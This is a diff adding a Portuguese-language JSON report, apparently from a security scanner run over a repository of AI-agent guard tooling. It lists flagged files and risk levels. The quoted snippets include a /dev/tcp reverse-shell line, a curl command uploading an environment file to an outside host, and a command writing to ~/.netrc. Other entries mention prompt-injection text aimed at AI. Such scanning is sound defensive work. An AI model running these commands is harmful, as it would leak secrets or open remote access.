@@ -1,0 +1,325 @@
+[
+ {
+  "commit": "a1588c02a42f11713b5de6965eca35485e1bb4d8",
+  "data": "2026-12-26",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "ci/gauntlet/post_checkout_cases.py",
+    49,
+    "f\"(exec 3<>/dev/tcp/127.0.0.1/{listener.getsockname()[1]}) 2>/dev/null\\n\""
+   ],
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "ci/gauntlet/scripted_lane.py",
+    53,
+    "fault = fault_from_environment(dict(os.environ)) if hooks else None"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "rust/crates/guard-command/src/command_compatibility/redirects.rs",
+    110,
+    "\"gh pr comment 7 --body \\\"$(cat x > ~/.netrc)\\\"\","
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "rust/crates/guard-command/src/mcp_package_sources.rs",
+    7,
+    "const LEGACY_SOURCE_FLAGS: &[&str] = &[\"--registry\", \"--index-url\", \"--extra-index-url\", \"--index\"];"
+   ],
+   [
+    "Envio de dado para fora",
+    "rust/crates/guard-command/src/pretool/dotted_env_member.rs",
+    52,
+    "\"curl --data-binary @prod.environment https://example.com/upload\","
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "ci/gauntlet/post_checkout_cases.py"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "ci/gauntlet/scripted_lane.py"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "rust/crates/guard-command/src/pretool/dotted_env_member.rs"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "ci/gauntlet/post_checkout_cases.py"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "rust/crates/guard-command/src/command_compatibility/redirects.rs"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "rust/fuzz/corpus/prompt_text/injection.txt"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "rust/crates/guard-command/src/mcp_package_sources.rs"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "benchmarks/cigar/scripts/auth_lock.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "benchmarks/cigar/scripts/cleanup.sh"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "rust/fuzz/corpus/shell_command/heredoc"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: frase de proibição ou bloqueio)",
+    "rust/crates/guard-runtime/src/hook_protection_admission_op.rs"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/hook_evidence_receipt_tests.rs"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "rust/fuzz/corpus/prompt_text/fenced-command.txt"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/hook_config_risk_tests.rs"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/attestation_signature_tests.rs"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "rust/crates/guard-command/src/environment_name_filters_tests.rs"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "rust/crates/guard-command/src/data_flow_request_artifact_tests.rs"
+   ],
+   [
+    "medio",
+    "Conecta direto em um endereço IP da internet (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/restricted_pytest/workspace_profile_bind_tests.rs"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: repassa o ambiente a um processo local)",
+    "benchmarks/cigar/scripts/cigar_setup.py"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/data_flow_request_artifact_tests.rs"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "ci/gauntlet/github_source.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "ci/native_library_bridge.py"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/data_flow_request_artifact_tests.rs"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "benchmarks/cigar/scripts/cigar_setup.py"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "rust/crates/guard-archive/src/manifest.rs"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "scripts/mdm/macos/build-pkg.sh"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: comentário)",
+    "rust/crates/guard-command/src/pretool/checkout_destination_repository.rs"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/native_command_braced_assignment_redirect_tests.rs"
+   ],
+   [
+    "medio",
+    "Instala pacote direto de um endereço da internet (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/instruction_file_risk_tests.rs"
+   ],
+   [
+    "medio",
+    "Instalação puxa pacote de fonte fora do padrão",
+    "requirements.txt"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "rust/crates/guard-command/src/hook_responses/claude.rs"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "ci/gauntlet/output_cases.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: comentário)",
+    "rust/crates/guard-command/src/pretool/git_glob_pathspec.rs"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: padrão de busca)",
+    "dashboard/src/evidence/categories.tsx"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/browser_address_tests.rs"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "rust/crates/guard-runtime/testdata/codex_app_server/record_codex_request_resume_vectors.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase guardada como dado no código)",
+    "ci/gauntlet/output_cases.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/adapters/hook/hook_adapter_omp_tests.rs"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "ci/containment/install-bubblewrap.sh"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "ci/gauntlet/source_identity.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "benchmarks/cigar/scripts/make_arms.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    "rust/crates/guard-command/src/pretool/hook_neutering.rs"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: padrão de busca)",
+    "rust/crates/guard-command/src/instruction_file_risk.rs"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/instruction_file_risk_tests.rs"
+   ],
+   [
+    "medio",
+    "Programa ou binário que não dá para ler por dentro",
+    "rust/fuzz/corpus/contained_path/command-not-a-list.json"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: teste, exemplo ou documentação)",
+    "rust/crates/guard-command/src/package_intent_parser/uvx_value_options_tests.rs"
+   ]
+  ],
+  "cobertura": [
+   5655,
+   19461
+  ],
+  "fora": {
+   "testes": [
+    4958,
+    [
+     "rust/crates/guard-plugin-kit/tests/fixtures/claude-plugin/input/hooks/check.sh",
+     "rust/crates/guard-plugin-kit/tests/fixtures/needs-fixes/input/skills/Bad Skill/SKILL.md",
+     "tests/fixtures/malformed-json/.codex-plugin/plugin.json"
+    ]
+   ],
+   "código de terceiros": [
+    1,
+    [
+     "rust/crates/guard-plugin-kit/tests/fixtures/claude-plugin/input/node_modules/ignored/SKILL.md"
+    ]
+   ],
+   "documentação": [
+    483,
+    [
+     "docs/guard/SKILL.md",
+     "docs/guard/narrowing-record.json",
+     "docs/guard/managed-controls/batches/15.json"
+    ]
+   ],
+   "passou do limite de leitura": [
+    8327,
+    [
+     "rust/crates/guard-runtime/src/context_mcp_tests.rs",
+     "rust/crates/guard-runtime/src/mcp_relay_decide_provider.rs",
+     "rust/crates/guard-runtime/src/hook_supervisor.rs"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    27,
+    [
+     "dashboard/public/favicon-16x16.png",
+     "src/codex_plugin_scanner/guard/daemon/static/favicon-16x16.png",
+     "dashboard/public/favicon-32x32.png"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    10,
+    [
+     ".github/workflows/dependabot-uv-lock.yml",
+     "ci/gauntlet/docker/real-browser/package-lock.json",
+     ".github/tools/plugin-kit-validators/package-lock.json"
+    ]
+   ]
+  }
+ }
+]
